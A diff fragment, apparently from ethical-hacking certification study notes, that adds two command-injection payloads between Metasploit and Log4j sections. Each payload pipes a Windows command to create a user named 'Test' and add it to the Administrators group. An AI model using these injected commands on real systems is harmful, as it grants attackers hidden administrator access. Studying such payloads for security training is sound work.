@@ -1330,6 +1330,14 @@ Metasploit:
 
 ![image](https://github.com/Dlopez86/CEH/assets/145257362/d2294a64-ab4e-4a8e-81f4-5b76a1b36851)
 
+`| net user Test /Add`
+
+`| net localgroup Administrators Test /Add`
+
+
+
+
+
 
 **Log4j Vulnerability**
 
